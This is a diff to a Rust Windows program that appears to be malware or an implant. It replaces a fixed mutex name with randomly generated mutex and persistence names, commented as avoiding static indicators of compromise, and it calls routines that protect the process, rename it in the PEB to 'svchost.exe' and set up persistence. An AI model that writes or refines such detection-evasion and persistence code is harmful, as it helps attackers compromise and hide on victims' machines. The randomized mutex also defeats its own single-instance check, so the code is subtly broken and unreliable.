@@ -9,20 +9,41 @@ mod commands;
 use std::thread;
 use std::time::Duration;
 
+// random name generator — xorshift64, no external crate
+fn gen_name() -> String {
+    use std::time::SystemTime;
+    let mut state = SystemTime::now()
+        .duration_since(SystemTime::UNIX_EPOCH)
+        .unwrap_or_default()
+        .as_nanos() as u64;
+    let chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+    let mut name = String::new();
+    for _ in 0..12 {
+        state = state.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
+        let idx = ((state >> 32) as usize) % chars.len();
+        name.push(chars.as_bytes()[idx] as char);
+    }
+    name
+}
+
 fn main() {
-    // mutex single-instance
+    // random persistence name — unique per install, not static IOC
+    let persist_name = gen_name();
+
+    // mutex — also random
+    let mutex_name = format!("Global\\{}", gen_name());
     unsafe {
         use windows::Win32::System::Threading::{OpenMutexW, CreateMutexW, SYNCHRONIZATION_ACCESS_RIGHTS};
         use windows::core::w;
-
+        let wname: Vec<u16> = mutex_name.encode_utf16().chain(std::iter::once(0)).collect();
         if OpenMutexW(
-            SYNCHRONIZATION_ACCESS_RIGHTS(0x00100000),  // SYNCHRONIZE
+            SYNCHRONIZATION_ACCESS_RIGHTS(0x00100000),
             false,
-            w!("Global\\binevinline-mutex"),
+            w::from_utf16(wname.as_ptr()),
         ).is_ok() {
             return;
         }
-        if let Ok(h) = CreateMutexW(None, true, w!("Global\\binevinline-mutex")) {
+        if let Ok(h) = CreateMutexW(None, true, w::from_utf16(wname.as_ptr())) {
             let _ = h;
         }
     }
@@ -46,7 +67,7 @@ fn main() {
     let _ = core::defense::protect_process();
     core::defense::rename_peb("svchost.exe");
 
-    features::persist::setup_persistence();
+    features::persist::setup_persistence(&persist_name);
 
     unsafe {
         use windows::Win32::System::Console::GetConsoleWindow;
